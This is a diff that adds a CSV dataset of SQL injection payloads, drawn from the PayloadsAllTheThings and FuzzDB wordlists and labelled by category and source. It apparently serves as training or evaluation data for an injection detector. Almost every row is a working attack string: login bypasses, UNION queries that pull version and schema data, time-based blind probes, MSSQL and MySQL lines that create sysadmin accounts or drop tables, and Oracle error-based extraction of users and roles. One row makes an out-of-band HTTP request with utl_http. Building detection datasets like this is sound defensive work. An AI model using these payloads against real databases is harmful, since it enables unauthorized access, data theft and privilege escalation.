@@ -1,0 +1,370 @@
+payload_id,payload,label,category,context,source,payload_raw,co_dau_noi
+exp5_00001,'&',0,sqli,,PATT/SQLi/Auth_Bypass.txt,'&',1
+exp5_00002,' or ''&',0,sqli,,PATT/SQLi/Auth_Bypass.txt,' or ''&',1
+exp5_00003,"""&""",0,sqli,,PATT/SQLi/Auth_Bypass.txt,"""&""",1
+exp5_00004,""" or """"&""",0,sqli,,PATT/SQLi/Auth_Bypass.txt,""" or """"&""",1
+exp5_00005,""") or (""x"")=(""x",0,sqli,,PATT/SQLi/Auth_Bypass.txt,""") or (""x"")=(""x",0
+exp5_00006,""")) or ((""x""))=((""x",0,sqli,,PATT/SQLi/Auth_Bypass.txt,""")) or ((""x""))=((""x",0
+exp5_00007,or 1=1--,0,sqli,,PATT/SQLi/Auth_Bypass.txt,or 1=1--,0
+exp5_00008,admin' or 1=1,0,sqli,,PATT/SQLi/Auth_Bypass.txt,admin' or 1=1,0
+exp5_00009,admin' or 1=1--,0,sqli,,PATT/SQLi/Auth_Bypass.txt,admin' or 1=1--,0
+exp5_00010,admin' or 1=1#,0,sqli,,PATT/SQLi/Auth_Bypass.txt,admin' or 1=1#,0
+exp5_00011,admin') or '1'='1,0,sqli,,PATT/SQLi/Auth_Bypass.txt,admin') or '1'='1,0
+exp5_00012,"admin"" --",0,sqli,,PATT/SQLi/Auth_Bypass.txt,"admin"" --",0
+exp5_00013,"admin"" #",0,sqli,,PATT/SQLi/Auth_Bypass.txt,"admin"" #",0
+exp5_00014,"admin"" or ""1""=""1",0,sqli,,PATT/SQLi/Auth_Bypass.txt,"admin"" or ""1""=""1",0
+exp5_00015,"admin""or 1=1 or """"=""",0,sqli,,PATT/SQLi/Auth_Bypass.txt,"admin""or 1=1 or """"=""",0
+exp5_00016,"admin"" or 1=1/*",0,sqli,,PATT/SQLi/Auth_Bypass.txt,"admin"" or 1=1/*",0
+exp5_00017,"admin"") or (""1""=""1""--",0,sqli,,PATT/SQLi/Auth_Bypass.txt,"admin"") or (""1""=""1""--",0
+exp5_00018,"admin"") or (""1""=""1""#",0,sqli,,PATT/SQLi/Auth_Bypass.txt,"admin"") or (""1""=""1""#",0
+exp5_00019,"admin"") or ""1""=""1""--",0,sqli,,PATT/SQLi/Auth_Bypass.txt,"admin"") or ""1""=""1""--",0
+exp5_00020,1' or 1.e(1) or '1'='1,0,sqli,,PATT/SQLi/Auth_Bypass.txt,1' or 1.e(1) or '1'='1,0
+exp5_00021,',0,sqli,,PATT/SQLi/Auth_Bypass2.txt,',0
+exp5_00022,""" --",0,sqli,,PATT/SQLi/Auth_Bypass2.txt,""" --",0
+exp5_00023,' or ''=',0,sqli,,PATT/SQLi/Auth_Bypass2.txt,' or ''=',0
+exp5_00024,' or 1=1,0,sqli,,PATT/SQLi/Auth_Bypass2.txt,' or 1=1,0
+exp5_00025,' or 1=1;#,0,sqli,,PATT/SQLi/Auth_Bypass2.txt,' or 1=1;#,1
+exp5_00026,') or '1'='1'/*,0,sqli,,PATT/SQLi/Auth_Bypass2.txt,') or '1'='1'/*,0
+exp5_00027,'or'1=1,0,sqli,,PATT/SQLi/Auth_Bypass2.txt,'or'1=1,0
+exp5_00028,""" or 1=1 –",0,sqli,,PATT/SQLi/Auth_Bypass2.txt,""" or 1=1 –",0
+exp5_00029,""" or 1=1#",0,sqli,,PATT/SQLi/Auth_Bypass2.txt,""" or 1=1#",0
+exp5_00030,' or 1=1 LIMIT 1;#,0,sqli,,PATT/SQLi/Auth_Bypass2.txt,' or 1=1 LIMIT 1;#,1
+exp5_00031,' or a=a--,0,sqli,,PATT/SQLi/Auth_Bypass2.txt,' or a=a--,0
+exp5_00032,') or ('a'='a,0,sqli,,PATT/SQLi/Auth_Bypass2.txt,') or ('a'='a,0
+exp5_00033,"') or ('a'='a and hi"") or (""a""=""a",0,sqli,,PATT/SQLi/Auth_Bypass2.txt,"') or ('a'='a and hi"") or (""a""=""a",0
+exp5_00034,' or 'one'='one–,0,sqli,,PATT/SQLi/Auth_Bypass2.txt,' or 'one'='one–,0
+exp5_00035,' or userid like '%,0,sqli,,PATT/SQLi/Auth_Bypass2.txt,' or userid like '%,0
+exp5_00036,' OR 'x'='x'#;,0,sqli,,PATT/SQLi/Auth_Bypass2.txt,' OR 'x'='x'#;,1
+exp5_00037,"' UNION ALL SELECT 1, @@version;#",0,sqli,,PATT/SQLi/Auth_Bypass2.txt,"' UNION ALL SELECT 1, @@version;#",1
+exp5_00038,"' UNION ALL SELECT system_user(),user();#",0,sqli,,PATT/SQLi/Auth_Bypass2.txt,"' UNION ALL SELECT system_user(),user();#",1
+exp5_00039,"' UNION select table_schema,table_name FROM information_Schema.tables;#",0,sqli,,PATT/SQLi/Auth_Bypass2.txt,"' UNION select table_schema,table_name FROM information_Schema.tables;#",1
+exp5_00040,"' and substring(password/text(),1,1)='7",0,sqli,,PATT/SQLi/Auth_Bypass2.txt,"' and substring(password/text(),1,1)='7",0
+exp5_00041,`,0,sqli,,PATT/SQLi/SQL-Injection,`,1
+exp5_00042,``,0,sqli,,PATT/SQLi/SQL-Injection,``,1
+exp5_00043,",",0,sqli,,PATT/SQLi/SQL-Injection,",",0
+exp5_00044,"""""",0,sqli,,PATT/SQLi/SQL-Injection,"""""",0
+exp5_00045,\,0,sqli,,PATT/SQLi/SQL-Injection,\,0
+exp5_00046,;,0,sqli,,PATT/SQLi/SQL-Injection,;,1
+exp5_00047,'LIKE',0,sqli,,PATT/SQLi/SQL-Injection,'LIKE',0
+exp5_00048,'=0--+,0,sqli,,PATT/SQLi/SQL-Injection,'=0--+,0
+exp5_00049,' AND id IS NULL; --,0,sqli,,PATT/SQLi/SQL-Injection,' AND id IS NULL; --,1
+exp5_00050,||		(double pipe) concatenate,0,sqli,,PATT/SQLi/SQL-Injection,||		(double pipe) concatenate,1
+exp5_00051,@variable	local variable,0,sqli,,PATT/SQLi/SQL-Injection,@variable	local variable,0
+exp5_00052,AND true,0,sqli,,PATT/SQLi/SQL-Injection,AND true,0
+exp5_00053,1' ORDER BY 2--+,0,sqli,,PATT/SQLi/SQL-Injection,1' ORDER BY 2--+,0
+exp5_00054,' GROUP BY columnnames having 1=1 --,0,sqli,,PATT/SQLi/SQL-Injection,' GROUP BY columnnames having 1=1 --,0
+exp5_00055,"' AND MID(VERSION(),1,1) = '5';",0,sqli,,PATT/SQLi/SQL-Injection,"' AND MID(VERSION(),1,1) = '5';",1
+exp5_00056,' and 1 in (select min(name) from sysobjects where xtype = 'U' and name > '.') --,0,sqli,,PATT/SQLi/SQL-Injection,' and 1 in (select min(name) from sysobjects where xtype = 'U' and name > '.') --,0
+exp5_00057,';WAITFOR DELAY '0:0:30'--,0,sqli,,PATT/SQLi/SQL-Injection,';WAITFOR DELAY '0:0:30'--,1
+exp5_00058,-- -	SQL comment,0,sqli,,PATT/SQLi/SQL-Injection,-- -	SQL comment,0
+exp5_00060,`	    Backtick,0,sqli,,PATT/SQLi/SQL-Injection,`	    Backtick,1
+exp5_00061,OR 1=0,0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,OR 1=0,0
+exp5_00062,HAVING 1=1,0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,HAVING 1=1,0
+exp5_00063,AND 1=1 AND '%'=',0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,AND 1=1 AND '%'=',0
+exp5_00064,AND 7300=7300 AND 'pKlZ'='pKlY,0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,AND 7300=7300 AND 'pKlZ'='pKlY,0
+exp5_00065,AND 7300=7300 AND ('pKlZ'='pKlY,0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,AND 7300=7300 AND ('pKlZ'='pKlY,0
+exp5_00066,AS INJECTX WHERE 1=1 AND 1=1--,0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,AS INJECTX WHERE 1=1 AND 1=1--,0
+exp5_00067,WHERE 1=1 AND 1=1,0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,WHERE 1=1 AND 1=1,0
+exp5_00068,ORDER BY 15--,0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,ORDER BY 15--,0
+exp5_00069,ORDER BY 18--,0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,ORDER BY 18--,0
+exp5_00070,ORDER BY 19--,0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,ORDER BY 19--,0
+exp5_00071,ORDER BY 21--,0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,ORDER BY 21--,0
+exp5_00072,ORDER BY 29--,0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,ORDER BY 29--,0
+exp5_00073,ORDER BY 20#,0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,ORDER BY 20#,0
+exp5_00074,ORDER BY 31337#,0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,ORDER BY 31337#,0
+exp5_00075,ORDER BY 2,0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,ORDER BY 2,0
+exp5_00076,ORDER BY 3,0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,ORDER BY 3,0
+exp5_00077,ORDER BY 28,0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,ORDER BY 28,0
+exp5_00078,%' AND 8310=8311 AND '%'=',0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,%' AND 8310=8311 AND '%'=',0
+exp5_00079,"and (select substring(@@version,3,1))='c'",0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,"and (select substring(@@version,3,1))='c'",0
+exp5_00080,"and (select substring(@@version,3,1))='S'",0,sqli,,PATT/SQLi/Generic_ErrorBased.txt,"and (select substring(@@version,3,1))='S'",0
+exp5_00081,"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13",0
+exp5_00082,"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21",0
+exp5_00083,"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28,29,30",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28,29,30",0
+exp5_00084,"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10--",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10--",0
+exp5_00085,"UNION ALL SELECT 1,2,3,4,5,6,7,8",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"UNION ALL SELECT 1,2,3,4,5,6,7,8",0
+exp5_00086,"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28",0
+exp5_00087,"UNION ALL SELECT 1,2,3,4,5,6#",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"UNION ALL SELECT 1,2,3,4,5,6#",0
+exp5_00088,"UNION SELECT @@VERSION,SLEEP(5),USER(),4#",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"UNION SELECT @@VERSION,SLEEP(5),USER(),4#",0
+exp5_00089,"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10,11,12,13,14,15,16#",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10,11,12,13,14,15,16#",0
+exp5_00090,"AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(88)+CHAR(88)))--",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(88)+CHAR(88)))--",0
+exp5_00091,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4",1
+exp5_00092,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8",1
+exp5_00093,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15",1
+exp5_00094,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27",1
+exp5_00095,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15--",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15--",1
+exp5_00096,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18--",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18--",1
+exp5_00097,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2#",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2#",1
+exp5_00098,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17#",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17#",1
+exp5_00099,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19#",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19#",1
+exp5_00100,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28,29#",0,sqli,,PATT/SQLi/Generic_UnionSelect.txt,"UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28,29#",1
+exp5_00101,# from wapiti,0,sqli,,PATT/SQLi/Generic_TimeBased.txt,# from wapiti,0
+exp5_00102,""" or sleep(5)#",0,sqli,,PATT/SQLi/Generic_TimeBased.txt,""" or sleep(5)#",0
+exp5_00103,1) or sleep(5)#,0,sqli,,PATT/SQLi/Generic_TimeBased.txt,1) or sleep(5)#,0
+exp5_00104,);waitfor delay '0:0:5'--,0,sqli,,PATT/SQLi/Generic_TimeBased.txt,);waitfor delay '0:0:5'--,1
+exp5_00105,');waitfor delay '0:0:5'--,0,sqli,,PATT/SQLi/Generic_TimeBased.txt,');waitfor delay '0:0:5'--,1
+exp5_00106,""");waitfor delay '0:0:5'--",0,sqli,,PATT/SQLi/Generic_TimeBased.txt,""");waitfor delay '0:0:5'--",1
+exp5_00107,1) or pg_sleep(5)--,0,sqli,,PATT/SQLi/Generic_TimeBased.txt,1) or pg_sleep(5)--,0
+exp5_00108,||pg_sleep(5)--,0,sqli,,PATT/SQLi/Generic_TimeBased.txt,||pg_sleep(5)--,1
+exp5_00109,1||pg_sleep(5)--,0,sqli,,PATT/SQLi/Generic_TimeBased.txt,1||pg_sleep(5)--,1
+exp5_00110,"""||pg_sleep(5)--",0,sqli,,PATT/SQLi/Generic_TimeBased.txt,"""||pg_sleep(5)--",1
+exp5_00111,')||pg_sleep(5)--,0,sqli,,PATT/SQLi/Generic_TimeBased.txt,')||pg_sleep(5)--,1
+exp5_00112,"""))||pg_sleep(5)--",0,sqli,,PATT/SQLi/Generic_TimeBased.txt,"""))||pg_sleep(5)--",1
+exp5_00113,SLEEP(5)=',0,sqli,,PATT/SQLi/Generic_TimeBased.txt,SLEEP(5)=',0
+exp5_00114,"benchmark(50000000,MD5(1))",0,sqli,,PATT/SQLi/Generic_TimeBased.txt,"benchmark(50000000,MD5(1))",0
+exp5_00115,pg_SLEEP(5)--,0,sqli,,PATT/SQLi/Generic_TimeBased.txt,pg_SLEEP(5)--,0
+exp5_00116,&&SLEEP(5),0,sqli,,PATT/SQLi/Generic_TimeBased.txt,&&SLEEP(5),1
+exp5_00117,&&SLEEP(5)--,0,sqli,,PATT/SQLi/Generic_TimeBased.txt,&&SLEEP(5)--,1
+exp5_00118,RANDOMBLOB(1000000000/2),0,sqli,,PATT/SQLi/Generic_TimeBased.txt,RANDOMBLOB(1000000000/2),0
+exp5_00119,"AND 2947=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(1000000000/2))))",0,sqli,,PATT/SQLi/Generic_TimeBased.txt,"AND 2947=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(1000000000/2))))",0
+exp5_00120,"SLEEP(1)/*' or SLEEP(1) or '"" or SLEEP(1) or ""*/",0,sqli,,PATT/SQLi/Generic_TimeBased.txt,"SLEEP(1)/*' or SLEEP(1) or '"" or SLEEP(1) or ""*/",0
+exp5_00121,SLEEP(1) /*‘ or SLEEP(1) or ‘“ or SLEEP(1) or “*/,0,sqli,,PATT/SQLi/SQLi_Polyglots.txt,SLEEP(1) /*‘ or SLEEP(1) or ‘“ or SLEEP(1) or “*/,0
+exp5_00122,"SELECT 1,2,IF(SUBSTR(@@version,1,1)<5,BENCHMARK(2000000,SHA1(0xDE7EC71F1)),SLEEP(1))/*'XOR(IF(SUBSTR(@@version,1,1)<5,BENCHMARK(2000000,SHA1(0xDE7EC71F1)),SLEEP(1)))OR'|""XOR(IF(SUBSTR(@@version,1,1)<5,BENCHMARK(2000000,SHA1(0xDE7EC71F1)),​SLEEP(1)))OR""*/ FROM some_table WHERE ex = ample",0,sqli,,PATT/SQLi/SQLi_Polyglots.txt,"SELECT 1,2,IF(SUBSTR(@@version,1,1)<5,BENCHMARK(2000000,SHA1(0xDE7EC71F1)),SLEEP(1))/*'XOR(IF(SUBSTR(@@version,1,1)<5,BENCHMARK(2000000,SHA1(0xDE7EC71F1)),SLEEP(1)))OR'|""XOR(IF(SUBSTR(@@version,1,1)<5,BENCHMARK(2000000,SHA1(0xDE7EC71F1)),​SLEEP(1)))OR""*/ FROM some_table WHERE ex = ample",1
+exp5_00123,1'1,0,sqli,,PATT/SQLi/FUZZDB_MYSQL.txt,1'1,0
+exp5_00124,1 exec sp_ (or exec xp_),0,sqli,,PATT/SQLi/FUZZDB_MYSQL.txt,1 exec sp_ (or exec xp_),0
+exp5_00125,1 and 1=1,0,sqli,,PATT/SQLi/FUZZDB_MYSQL.txt,1 and 1=1,0
+exp5_00126,1' and 1=(select count(*) from tablenames); --,0,sqli,,PATT/SQLi/FUZZDB_MYSQL.txt,1' and 1=(select count(*) from tablenames); --,1
+exp5_00127,1 or 1=1,0,sqli,,PATT/SQLi/FUZZDB_MYSQL.txt,1 or 1=1,0
+exp5_00128,1' or '1'='1,0,sqli,,PATT/SQLi/FUZZDB_MYSQL.txt,1' or '1'='1,0
+exp5_00129,# you will need to customize/modify some of the values in the queries for best effect,0,sqli,,PATT/SQLi/FUZZDB_MSSQL.txt,# you will need to customize/modify some of the values in the queries for best effect,0
+exp5_00131,'create user name identified by 'pass123' --,0,sqli,,PATT/SQLi/FUZZDB_MSSQL.txt,'create user name identified by 'pass123' --,0
+exp5_00132,'create user name identified by pass123 temporary tablespace temp default tablespace users;,0,sqli,,PATT/SQLi/FUZZDB_MSSQL.txt,'create user name identified by pass123 temporary tablespace temp default tablespace users;,1
+exp5_00133,' ; drop table temp --,0,sqli,,PATT/SQLi/FUZZDB_MSSQL.txt,' ; drop table temp --,1
+exp5_00134,"'exec sp_addlogin 'name' , 'password' --",0,sqli,,PATT/SQLi/FUZZDB_MSSQL.txt,"'exec sp_addlogin 'name' , 'password' --",0
+exp5_00135,"' exec sp_addsrvrolemember 'name' , 'sysadmin' --",0,sqli,,PATT/SQLi/FUZZDB_MSSQL.txt,"' exec sp_addsrvrolemember 'name' , 'sysadmin' --",0
+exp5_00136,"' insert into mysql.user (user, host, password) values ('name', 'localhost', password('pass123')) --",0,sqli,,PATT/SQLi/FUZZDB_MSSQL.txt,"' insert into mysql.user (user, host, password) values ('name', 'localhost', password('pass123')) --",0
+exp5_00137,' grant connect to name; grant resource to name; --,0,sqli,,PATT/SQLi/FUZZDB_MSSQL.txt,' grant connect to name; grant resource to name; --,1
+exp5_00138,"' insert into users(login, password, level) values( char(0x70) + char(0x65) + char(0x74) + char(0x65) + char(0x72) + char(0x70) + char(0x65) + char(0x74) + char(0x65) + char(0x72),char(0x64)",0,sqli,,PATT/SQLi/FUZZDB_MSSQL.txt,"' insert into users(login, password, level) values( char(0x70) + char(0x65) + char(0x74) + char(0x65) + char(0x72) + char(0x70) + char(0x65) + char(0x74) + char(0x65) + char(0x72),char(0x64)",0
+exp5_00139,' union (select @@version) --,0,sqli,,PATT/SQLi/FUZZDB_MSSQL.txt,' union (select @@version) --,0
+exp5_00140,"' union (select NULL, (select @@version)) --",0,sqli,,PATT/SQLi/FUZZDB_MSSQL.txt,"' union (select NULL, (select @@version)) --",0
+exp5_00141,"' union (select NULL, NULL, (select @@version)) --",0,sqli,,PATT/SQLi/FUZZDB_MSSQL.txt,"' union (select NULL, NULL, (select @@version)) --",0
+exp5_00142,"' union (select NULL, NULL, NULL,  (select @@version)) --",0,sqli,,PATT/SQLi/FUZZDB_MSSQL.txt,"' union (select NULL, NULL, NULL,  (select @@version)) --",0
+exp5_00143,"' union (select NULL, NULL, NULL, NULL,  (select @@version)) --",0,sqli,,PATT/SQLi/FUZZDB_MSSQL.txt,"' union (select NULL, NULL, NULL, NULL,  (select @@version)) --",0
+exp5_00144,"' union (select NULL, NULL, NULL, NULL,  NULL, (select @@version)) --",0,sqli,,PATT/SQLi/FUZZDB_MSSQL.txt,"' union (select NULL, NULL, NULL, NULL,  NULL, (select @@version)) --",0
+exp5_00145,’ or ‘1’=’1,0,sqli,,PATT/SQLi/FUZZDB_Oracle.txt,’ or ‘1’=’1,0
+exp5_00146,'||utl_http.request('httP://192.168.1.1/')||',0,sqli,,PATT/SQLi/FUZZDB_Oracle.txt,'||utl_http.request('httP://192.168.1.1/')||',1
+exp5_00147,"' || myappadmin.adduser('admin', 'newpass') || '",0,sqli,,PATT/SQLi/FUZZDB_Oracle.txt,"' || myappadmin.adduser('admin', 'newpass') || '",1
+exp5_00148,' AND 1=utl_inaddr.get_host_address((SELECT banner FROM v$version WHERE ROWNUM=1)) AND 'i'='i,0,sqli,,PATT/SQLi/FUZZDB_Oracle.txt,' AND 1=utl_inaddr.get_host_address((SELECT banner FROM v$version WHERE ROWNUM=1)) AND 'i'='i,0
+exp5_00149,' AND 1=utl_inaddr.get_host_address((SELECT SYS.LOGIN_USER FROM DUAL)) AND 'i'='i,0,sqli,,PATT/SQLi/FUZZDB_Oracle.txt,' AND 1=utl_inaddr.get_host_address((SELECT SYS.LOGIN_USER FROM DUAL)) AND 'i'='i,0
+exp5_00150,' AND 1=utl_inaddr.get_host_address((SELECT host_name FROM v$instance)) AND 'i'='i,0,sqli,,PATT/SQLi/FUZZDB_Oracle.txt,' AND 1=utl_inaddr.get_host_address((SELECT host_name FROM v$instance)) AND 'i'='i,0
+exp5_00151,' AND 1=utl_inaddr.get_host_address((SELECT global_name FROM global_name)) AND 'i'='i,0,sqli,,PATT/SQLi/FUZZDB_Oracle.txt,' AND 1=utl_inaddr.get_host_address((SELECT global_name FROM global_name)) AND 'i'='i,0
+exp5_00152,' AND 1=utl_inaddr.get_host_address((SELECT COUNT(DISTINCT(column_name)) FROM sys.all_tab_columns)) AND 'i'='i,0,sqli,,PATT/SQLi/FUZZDB_Oracle.txt,' AND 1=utl_inaddr.get_host_address((SELECT COUNT(DISTINCT(column_name)) FROM sys.all_tab_columns)) AND 'i'='i,0
+exp5_00153,"' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(USERNAME) FROM (SELECT DISTINCT(USERNAME), ROWNUM AS LIMIT FROM SYS.ALL_USERS) WHERE LIMIT=2)) AND 'i'='i",0,sqli,,PATT/SQLi/FUZZDB_Oracle.txt,"' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(USERNAME) FROM (SELECT DISTINCT(USERNAME), ROWNUM AS LIMIT FROM SYS.ALL_USERS) WHERE LIMIT=2)) AND 'i'='i",0
+exp5_00154,"' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(table_name) FROM (SELECT DISTINCT(table_name), ROWNUM AS LIMIT FROM sys.all_tables) WHERE LIMIT=2)) AND 'i'='i",0,sqli,,PATT/SQLi/FUZZDB_Oracle.txt,"' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(table_name) FROM (SELECT DISTINCT(table_name), ROWNUM AS LIMIT FROM sys.all_tables) WHERE LIMIT=2)) AND 'i'='i",0
+exp5_00155,"' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(column_name) FROM (SELECT DISTINCT(column_name), ROWNUM AS LIMIT FROM all_tab_columns) WHERE LIMIT=2)) AND 'i'='i",0,sqli,,PATT/SQLi/FUZZDB_Oracle.txt,"' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(column_name) FROM (SELECT DISTINCT(column_name), ROWNUM AS LIMIT FROM all_tab_columns) WHERE LIMIT=2)) AND 'i'='i",0
+exp5_00156,"' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(USERNAME) FROM (SELECT DISTINCT(USERNAME), ROWNUM AS LIMIT FROM SYS.ALL_USERS) WHERE LIMIT=4)) AND 'i'='i",0,sqli,,PATT/SQLi/FUZZDB_Oracle.txt,"' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(USERNAME) FROM (SELECT DISTINCT(USERNAME), ROWNUM AS LIMIT FROM SYS.ALL_USERS) WHERE LIMIT=4)) AND 'i'='i",0
+exp5_00157,"' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(granted_role) FROM (SELECT DISTINCT(granted_role), ROWNUM AS LIMIT FROM dba_role_privs WHERE GRANTEE=SYS.LOGINUSER) WHERE LIMIT=4)) AND 'i'='i",0,sqli,,PATT/SQLi/FUZZDB_Oracle.txt,"' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(granted_role) FROM (SELECT DISTINCT(granted_role), ROWNUM AS LIMIT FROM dba_role_privs WHERE GRANTEE=SYS.LOGINUSER) WHERE LIMIT=4)) AND 'i'='i",0
+exp5_00158,"' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(table_name) FROM (SELECT DISTINCT(table_name), ROWNUM AS LIMIT FROM sys.all_tables) WHERE LIMIT=6)) AND 'i'='i",0,sqli,,PATT/SQLi/FUZZDB_Oracle.txt,"' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(table_name) FROM (SELECT DISTINCT(table_name), ROWNUM AS LIMIT FROM sys.all_tables) WHERE LIMIT=6)) AND 'i'='i",0
+exp5_00159,"' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(column_name) FROM (SELECT DISTINCT(column_name), ROWNUM AS LIMIT FROM all_tab_columns) WHERE LIMIT=6)) AND 'i'='i",0,sqli,,PATT/SQLi/FUZZDB_Oracle.txt,"' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(column_name) FROM (SELECT DISTINCT(column_name), ROWNUM AS LIMIT FROM all_tab_columns) WHERE LIMIT=6)) AND 'i'='i",0
+exp5_00160,"' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(granted_role) FROM (SELECT DISTINCT(granted_role), ROWNUM AS LIMIT FROM dba_role_privs WHERE GRANTEE=SYS.LOGINUSER) WHERE LIMIT=6)) AND 'i'='i",0,sqli,,PATT/SQLi/FUZZDB_Oracle.txt,"' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(granted_role) FROM (SELECT DISTINCT(granted_role), ROWNUM AS LIMIT FROM dba_role_privs WHERE GRANTEE=SYS.LOGINUSER) WHERE LIMIT=6)) AND 'i'='i",0
